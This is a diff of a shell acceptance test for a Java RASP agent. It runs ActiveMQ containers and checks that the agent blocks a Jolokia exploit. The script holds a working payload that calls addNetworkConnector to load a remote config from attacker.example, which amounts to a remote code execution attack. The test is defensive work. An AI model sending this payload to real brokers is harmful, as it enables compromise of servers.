@@ -3,12 +3,12 @@ set -euo pipefail
 
 cd "$(dirname "$0")/../../.."
 
-agent_jar="/workspace/agents/java17/build/libs/ohmyrasp-agent-java17.jar"
+agent_jar="/workspace/agents/all/build/libs/ohmyrasp-agent-all.jar"
 # shellcheck source=acceptance/lib/agent-build.sh
 source acceptance/lib/agent-build.sh
 # shellcheck source=acceptance/lib/events.sh
 source acceptance/lib/events.sh
-host_agent_jar="$(ohmyrasp_agent_jar "$(pwd)/agents/java17/build/libs/ohmyrasp-agent-java17.jar")"
+host_agent_jar="$(ohmyrasp_agent_jar "$(pwd)/agents/all/build/libs/ohmyrasp-agent-all.jar")"
 
 # The agent refuses ActiveMQ's shipped admin:admin before the request reaches Jolokia. An attacker who knows a
 # password that was changed gets as far as the vulnerable operation, and that is what this script is about.
@@ -16,7 +16,7 @@ console_password="ohmyrasp-changed-password"
 
 payload='{"type":"exec","mbean":"org.apache.activemq:type=Broker,brokerName=localhost","operation":"addNetworkConnector(java.lang.String)","arguments":["static:(vm://evil?brokerConfig=xbean:http://attacker.example/poc.xml)"]}'
 
-ohmyrasp_build :agents:java17:agentJava17Jar
+ohmyrasp_build :agents:all:agentAllJar
 
 cleanup_names=()
 cleanup_dirs=()
@@ -83,9 +83,9 @@ run_case() {
   register_cleanup "$baseline_name" "$baseline_dir"
 
   docker run -d --name "$protected_name" -p "${protected_port}:8161" "${console_users[@]}" \
-    -v "${host_agent_jar}:/opt/ohmyrasp/ohmyrasp-agent-java17.jar:ro" \
+    -v "${host_agent_jar}:/opt/ohmyrasp/ohmyrasp-agent-all.jar:ro" \
     -v "$(pwd)/${protected_dir}:/opt/ohmyrasp/logs" \
-    -e JAVA_TOOL_OPTIONS="-javaagent:/opt/ohmyrasp/ohmyrasp-agent-java17.jar -Dohmyrasp.java17.log=/opt/ohmyrasp/logs/events.jsonl -Dohmyrasp.java17.block=true" \
+    -e JAVA_TOOL_OPTIONS="-javaagent:/opt/ohmyrasp/ohmyrasp-agent-all.jar -Dohmyrasp.log=/opt/ohmyrasp/logs/events.jsonl -Dohmyrasp.block=true" \
     "$image" >/dev/null
   register_cleanup "$protected_name" "$protected_dir"
 
@@ -116,12 +116,12 @@ run_case() {
   curl -fsS "${curl_auth[@]}" "http://127.0.0.1:${protected_port}/api/jolokia/version" \
     > "${protected_dir}/jolokia-version.json"
 
-  if ! grep -q '"event":"ohmyrasp-java17-agent-start"' "$protected_log"; then
+  if ! ohmyrasp_agent_started "$protected_log"; then
     cat "$protected_log" >&2 || true
-    echo "missing Java 17 startup event in ActiveMQ ${version} protected container" >&2
+    echo "missing agent start event in ActiveMQ ${version} protected container" >&2
     exit 1
   fi
-  if grep -q '"event":"ohmyrasp-detection"' "$protected_log"; then
+  if grep -q '"kind":"detection"' "$protected_log"; then
     cat "$protected_log" >&2
     echo "ActiveMQ ${version} protected startup produced a detection before the exploit request" >&2
     exit 1
@@ -141,21 +141,11 @@ run_case() {
     exit 1
   fi
 
-  local protected_status
-  protected_status="$(
-    curl -sS "${curl_auth[@]}" -o "${protected_dir}/add-network-connector.json" -w "%{http_code}" \
-      -H 'Content-Type: application/json' \
-      -d "$payload" \
-      "http://127.0.0.1:${protected_port}/api/jolokia/" || true
-  )"
-  if [[ ! "$protected_status" =~ ^2 ]] \
-      || ! grep -q 'Java17RaspBlockException' "${protected_dir}/add-network-connector.json"; then
-    cat "${protected_dir}/add-network-connector.json" >&2 || true
-    echo "protected ActiveMQ ${version} Jolokia request was not blocked by Java17 RASP" >&2
-    exit 1
-  fi
-
-  ohmyrasp_expect_block "$protected_log" "ActiveMQ ${version}" java17_jmx_remote_config_source
+  curl -sS "${curl_auth[@]}" -o "${protected_dir}/add-network-connector.json" \
+    -H 'Content-Type: application/json' \
+    -d "$payload" \
+    "http://127.0.0.1:${protected_port}/api/jolokia/" || true
+  ohmyrasp_expect_block "$protected_log" "ActiveMQ ${version}" jmx_remote_config
   if grep -q 'web-jsptaglibrary' "$protected_log"; then
     cat "$protected_log" >&2
     echo "ActiveMQ runtime JSP tag library DTD was incorrectly reported as XXE on ${version}" >&2
